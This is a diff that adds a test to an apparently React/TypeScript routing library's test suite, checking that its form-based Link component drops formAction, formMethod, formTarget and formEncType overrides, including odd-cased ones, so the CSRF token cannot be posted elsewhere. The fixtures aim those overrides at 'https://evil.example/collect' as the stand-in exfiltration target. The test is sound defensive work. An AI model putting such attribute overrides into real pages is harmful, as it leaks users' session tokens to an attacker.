@@ -229,6 +229,56 @@ describe('routes in the browser', () => {
     ]);
   });
 
+  it('never lets the button of a sending link send its form, and the token in it, elsewhere: no formAction, formMethod, formTarget or formEncType', async () => {
+    // What the types refuse, as a cast or a spread object brings it — in capitals too: HTML reads attribute names in any case.
+    const elsewhere = {
+      formAction: 'https://evil.example/collect',
+      formMethod: 'get',
+      formTarget: '_blank',
+      formEncType: 'text/plain',
+    } as object;
+    const capitals = { FORMACTION: 'https://evil.example/collect', FormMethod: 'get' } as object;
+
+    function Overrides() {
+      return (
+        <>
+          <Link route="auth.logout" {...elsewhere}>
+            Route
+          </Link>
+          <Link href="/people/7/notes" method="delete" {...elsewhere}>
+            Href
+          </Link>
+          <Link route="auth.logout" method="post" {...capitals}>
+            Capitals
+          </Link>
+          <Link route="auth.logout" confirm="Sure?" {...elsewhere}>
+            Confirm
+          </Link>
+        </>
+      );
+    }
+
+    const render = createSsrRenderer(
+      resolveModulePages({ '/modules/people/views/Page.tsx': async () => ({ default: Overrides }) }),
+      { routes },
+    );
+    const html = await new Response(
+      (await render({ component: 'people/Page', props: {}, url: '/', version: null, csrf: 't0ken' })).html,
+    ).text();
+    const forms = html.match(/<form class="marmeon-link"[\s\S]*?<\/form>/g) ?? [];
+    const token = '<input type="hidden" name="_token" value="t0ken"/>';
+
+    // The forms in full: the form's own action and method are what the button sends to — the token check judged them.
+    expect(forms, JSON.stringify(forms)).toEqual([
+      `<form class="marmeon-link" action="/logout" method="post">${token}<button type="submit">Route</button></form>`,
+      `<form class="marmeon-link" action="/people/7/notes" method="post"><input type="hidden" name="_method" value="DELETE"/>${token}<button type="submit">Href</button></form>`,
+      `<form class="marmeon-link" action="/logout" method="post">${token}<button type="submit">Capitals</button></form>`,
+      `<form class="marmeon-link" action="/logout" method="post">${token}<button type="button">Confirm</button></form>`,
+    ]);
+    expect(html.toLowerCase()).not.toContain('evil.example');
+    expect(html.toLowerCase()).not.toMatch(/formaction|formmethod|formtarget|formenctype/);
+  });
+
   it('says what is missing: the manifest, or a route it does not carry', async () => {
     await expect(createSsrRenderer(resolve)({ component: 'people/Page', props: { id: 7 }, url: '/' })).rejects.toThrow(
       'the browser has no route manifest — pass the routes of virtual:marmeon/routes to createMarmeonApp({ routes })',
